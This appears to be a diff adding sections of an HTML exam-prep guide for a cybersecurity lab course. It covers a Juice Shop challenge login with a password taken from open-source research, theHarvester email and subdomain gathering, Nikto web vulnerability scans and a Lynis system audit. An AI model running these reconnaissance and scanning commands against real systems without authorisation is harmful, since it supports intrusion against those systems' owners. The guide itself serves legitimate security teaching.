+      <p>Search YouTube for: <strong>"MC SafeSearch - Protect Ya Passwordz"</strong><br>
+         His pet's name (and therefore password) is: <strong><code>Mr. Noodles</code></strong></p>
+    </div>
+    <div class="step">
+      <div class="step-label">Step 2 – Login</div>
+      <p>1. Go to <code>http://localhost:3000/#/login</code><br>
+         2. Email: <code>mc.safesearch@juice-sh.op</code><br>
+         3. Password: <code>Mr. Noodles</code><br>
+         4. Login → Challenge solved ✓</p>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════ theHARVESTER ═══════════════════════════════ -->
+<div class="section" id="s16">
+  <div class="section-header">
+    <div class="section-num">11</div>
+    <div class="section-title">Information Gathering with theHarvester</div>
+    <div class="section-tool">THEHARVESTER</div>
+  </div>
+  <div class="section-body">
+
+    <div class="sub">Objective</div>
+    <p style="color:var(--text);font-size:13.5px;">Gather emails, subdomains, hosts, and employee names of a target domain using public sources (OSINT).</p>
+
+    <div class="sub">Step 1 – Install theHarvester</div>
+    <div class="step">
+      <div class="cmd"><span class="prompt">$</span> sudo apt update
+<span class="prompt">$</span> sudo apt install theharvester -y
+<span class="comment"># OR install from pip:</span>
+<span class="prompt">$</span> pip3 install theHarvester --break-system-packages
+<span class="prompt">$</span> theHarvester -h   <span class="comment"># verify</span></div>
+    </div>
+
+    <div class="sub">Step 2 – Basic Usage Syntax</div>
+    <div class="step">
+      <div class="cmd">theHarvester <span class="flag">-d</span> &lt;domain&gt; <span class="flag">-b</span> &lt;source&gt; <span class="flag">-l</span> &lt;limit&gt;
+
+<span class="flag">-d</span>   target domain (e.g. example.com)
+<span class="flag">-b</span>   data source (google, bing, linkedin, twitter, etc.)
+<span class="flag">-l</span>   limit results (default 500)
+<span class="flag">-f</span>   save output to HTML/XML file</div>
+    </div>
+
+    <div class="sub">Step 3 – Gather Emails &amp; Subdomains</div>
+    <div class="step">
+      <div class="step-label">Search using multiple sources</div>
+      <div class="cmd"><span class="comment"># Using Google as source:</span>
+<span class="prompt">$</span> theHarvester <span class="flag">-d</span> <span class="target">example.com</span> <span class="flag">-b</span> google <span class="flag">-l</span> 200
+
+<span class="comment"># Using Bing:</span>
+<span class="prompt">$</span> theHarvester <span class="flag">-d</span> <span class="target">example.com</span> <span class="flag">-b</span> bing
+
+<span class="comment"># Using all available sources:</span>
+<span class="prompt">$</span> theHarvester <span class="flag">-d</span> <span class="target">example.com</span> <span class="flag">-b</span> all
+
+<span class="comment"># Use anubis for subdomain enumeration (no API key needed):</span>
+<span class="prompt">$</span> theHarvester <span class="flag">-d</span> <span class="target">example.com</span> <span class="flag">-b</span> anubis,dnsdumpster,crtsh</div>
+    </div>
+
+    <div class="sub">Step 4 – Save Output to File</div>
+    <div class="step">
+      <div class="cmd"><span class="prompt">$</span> theHarvester <span class="flag">-d</span> <span class="target">example.com</span> <span class="flag">-b</span> google <span class="flag">-f</span> output_report
+
+<span class="comment"># Creates: output_report.xml and output_report.html</span>
+<span class="comment"># Open HTML report in browser for nice view</span></div>
+    </div>
+
+    <div class="sub">Step 5 – Example with a Real Domain (for lab)</div>
+    <div class="step">
+      <div class="cmd"><span class="comment"># Try on a public domain for practice:</span>
+<span class="prompt">$</span> theHarvester <span class="flag">-d</span> <span class="target">kali.org</span> <span class="flag">-b</span> crtsh,dnsdumpster <span class="flag">-l</span> 100
+
+<span class="comment"># Output will show:</span>
+<span class="success">[*] Emails found: admin@kali.org, ...</span>
+<span class="success">[*] Hosts found: www.kali.org, docs.kali.org, ...</span></div>
+    </div>
+
+    <div class="note"><strong>Available sources:</strong> google, bing, yahoo, linkedin, twitter, github, anubis, dnsdumpster, crtsh, hackertarget, shodan (needs API key), hunter (needs API key)</div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════ NIKTO ═══════════════════════════════ -->
+<div class="section" id="s17">
+  <div class="section-header">
+    <div class="section-num">14</div>
+    <div class="section-title">Vulnerability Assessment using Nikto</div>
+    <div class="section-tool">NIKTO</div>
+  </div>
+  <div class="section-body">
+
+    <div class="sub">Objective</div>
+    <p style="color:var(--text);font-size:13.5px;">Scan a web server for known vulnerabilities, misconfigurations, default files, and outdated software.</p>
+
+    <div class="sub">Step 1 – Install Nikto</div>
+    <div class="step">
+      <div class="cmd"><span class="prompt">$</span> sudo apt install nikto -y
+<span class="prompt">$</span> nikto -Version   <span class="comment"># verify</span></div>
+    </div>
+
+    <div class="sub">Step 2 – Basic Scan</div>
+    <div class="step">
+      <div class="cmd"><span class="comment"># Scan a web server (use Juice Shop for lab):</span>
+<span class="prompt">$</span> nikto <span class="flag">-h</span> http://localhost:3000
+
+<span class="comment"># Scan with specific port:</span>
+<span class="prompt">$</span> nikto <span class="flag">-h</span> <span class="target">192.168.1.10</span> <span class="flag">-p</span> 80
+
+<span class="comment"># Scan HTTPS target:</span>
+<span class="prompt">$</span> nikto <span class="flag">-h</span> https://example.com <span class="flag">-ssl</span></div>
+    </div>
+
+    <div class="sub">Step 3 – Common Options</div>
+    <div class="step">
+      <div class="cmd">nikto <span class="flag">-h</span> &lt;target&gt; <span class="flag">-o</span> output.html <span class="flag">-Format</span> html
+<span class="comment"># Save output as HTML report</span>
+
+nikto <span class="flag">-h</span> &lt;target&gt; <span class="flag">-Tuning</span> 1
+<span class="comment"># Tuning: 1=Files, 2=Misconfig, 3=InfoDisc, 4=Injection, 5=RCE, etc.</span>
+
+nikto <span class="flag">-h</span> &lt;target&gt; <span class="flag">-useragent</span> "Mozilla/5.0 ..."
+<span class="comment"># Spoof user agent</span>
+
+nikto <span class="flag">-h</span> &lt;target&gt; <span class="flag">-nointeractive</span>
+<span class="comment"># Run without prompts (good for scripts)</span></div>
+    </div>
+
+    <div class="sub">Step 4 – Full Scan with HTML Output (Lab Command)</div>
+    <div class="step">
+      <div class="cmd"><span class="prompt">$</span> nikto <span class="flag">-h</span> http://localhost:3000 <span class="flag">-o</span> nikto_scan.html <span class="flag">-Format</span> htm
+
+<span class="comment"># Open report:</span>
+<span class="prompt">$</span> firefox nikto_scan.html</div>
+    </div>
+
+    <div class="sub">Step 5 – Understanding Output</div>
+    <div class="step">
+      <div class="cmd"><span class="success">+ Server: Node.js/Express</span>
+<span class="success">+ The anti-clickjacking X-Frame-Options header is not present.</span>
+<span class="success">+ Uncommon header 'x-content-type-options' found.</span>
+<span class="success">+ /ftp: Directory indexing found.</span>
+<span class="success">+ /ftp/: Directory indexing found.</span>
+<span class="comment"># Each line = a vulnerability or info disclosure found</span>
+<span class="comment"># OSVDB-XXXXX codes link to vulnerability database entries</span></div>
+    </div>
+
+    <div class="note"><strong>For lab:</strong> Run against Juice Shop (localhost:3000). You'll find many intentional vulnerabilities including open FTP directory, missing security headers, and more.</div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════ LYNIS ═══════════════════════════════ -->
+<div class="section" id="s18">
+  <div class="section-header">
+    <div class="section-num">12</div>
+    <div class="section-title">IT Audit using Lynis</div>
+    <div class="section-tool">LYNIS</div>
+  </div>
+  <div class="section-body">
+
+    <div class="sub">Objective</div>
+    <p style="color:var(--text);font-size:13.5px;">Perform a security audit of your Linux system — checks system hardening, misconfigurations, installed packages, file permissions, and more.</p>
+
+    <div class="sub">Step 1 – Install Lynis</div>
+    <div class="step">
+      <div class="cmd"><span class="prompt">$</span> sudo apt update
+<span class="prompt">$</span> sudo apt install lynis -y
+<span class="prompt">$</span> lynis --version   <span class="comment"># verify (should show 3.x.x)</span></div>
+    </div>
+
+    <div class="sub">Step 2 – Run Full System Audit</div>
+    <div class="step">
+      <div class="step-label">Main command — takes 2-5 minutes</div>
+      <div class="cmd"><span class="prompt">$</span> sudo lynis audit system
+
+<span class="comment"># Non-interactive mode (no prompts — good for exams):</span>
+<span class="prompt">$</span> sudo lynis audit system --quick</div>
+    </div>
+
+    <div class="sub">Step 3 – Understanding the Output Sections</div>
+    <div class="step">
+      <div class="cmd"><span class="comment">Lynis scans these categories and prints results:</span>
+
+<span class="success">[ System Tools ]</span>          <span class="comment"># checks for compiler, tools</span>
+<span class="success">[ Boot and Services ]</span>      <span class="comment"># bootloader, startup services</span>
+<span class="success">[ Kernel ]</span>                 <span class="comment"># kernel modules, params</span>
+<span class="success">[ Memory and Processes ]</span>   <span class="comment"># zombie processes, memory limits</span>
+<span class="success">[ Users / Groups ]</span>         <span class="comment"># password policy, sudoers</span>
+<span class="success">[ Shells ]</span>                 <span class="comment"># shell timeouts</span>
+<span class="success">[ File Systems ]</span>           <span class="comment"># mount options, /tmp permissions</span>
+<span class="success">[ Ports and Packages ]</span>     <span class="comment"># open ports, vulnerable packages</span>
+<span class="success">[ Networking ]</span>             <span class="comment"># IPv6, firewalls, DNS</span>
+<span class="success">[ Printers ]</span>               <span class="comment"># CUPS service</span>
+<span class="success">[ Software: firewalls ]</span>    <span class="comment"># iptables, ufw, firewalld</span>
+<span class="success">[ Software: webserver ]</span>    <span class="comment"># apache/nginx configs</span>
+<span class="success">[ Logging and Audit ]</span>      <span class="comment"># syslog, auditd</span>
+<span class="success">[ File Integrity ]</span>         <span class="comment"># AIDE, Tripwire</span>
+<span class="success">[ Malware ]</span>                <span class="comment"># rootkit checks</span>
+<span class="success">[ Security Frameworks ]</span>    <span class="comment"># SELinux, AppArmor</span></div>
+    </div>
+
+    <div class="sub">Step 4 – Key Output Lines to Note</div>
+    <div class="step">
+      <div class="cmd"><span class="comment"># At end of scan, look for:</span>
+
+<span class="warn">  [WARNING]</span>  = Active problem to fix
+<span class="success">  [OK]     </span>  = Security check passed
+<span class="comment">  [INFO]   </span>  = Informational, not critical
+<span class="target">  [SUGGESTION]</span> = Hardening recommendation
+
+<span class="comment"># Final Hardening Index score (0-100):</span>
+<span class="success">  Hardening index : 65 [#############       ]</span>
+<span class="comment"># Higher = more secure. Most default Kali systems score 55-70</span></div>
+    </div>
+
+    <div class="sub">Step 5 – View Full Report</div>
+    <div class="step">
+      <div class="cmd"><span class="comment"># Lynis saves full log automatically:</span>
+<span class="prompt">$</span> cat /var/log/lynis.log
+
+<span class="comment"># View hardening suggestions summary:</span>
+<span class="prompt">$</span> sudo lynis show suggestions
+
+<span class="comment"># View only warnings:</span>
+<span class="prompt">$</span> sudo lynis show warnings
+
+<span class="comment"># Check details on a specific test:</span>
+<span class="prompt">$</span> sudo lynis show details AUTH-9228</div>
+    </div>
+
+    <div class="sub">Step 6 – Audit Only Specific Category</div>
+    <div class="step">
+      <div class="cmd"><span class="comment"># Only audit firewall:</span>
+<span class="prompt">$</span> sudo lynis audit system --tests-from-group firewall
+
+<span class="comment"># Only audit networking:</span>
+<span class="prompt">$</span> sudo lynis audit system --tests-from-group networking
+
+<span class="comment"># Only audit authentication:</span>
+<span class="prompt">$</span> sudo lynis audit system --tests-from-group authentication</div>
+    </div>
+
+    <div class="note"><strong>For exam writeup:</strong> Note the Hardening Index score and at least 3-5 WARNINGs or SUGGESTIONs from your scan output. Include the lynis version and date in your practical file.</div>
+  </div>
+</div>
+
+</main>
+<footer>TYBCA CYBER SECURITY LAB EXAM GUIDE · Roll No: 2305021 · Generated for exam preparation</footer>
+</body>
+</html>
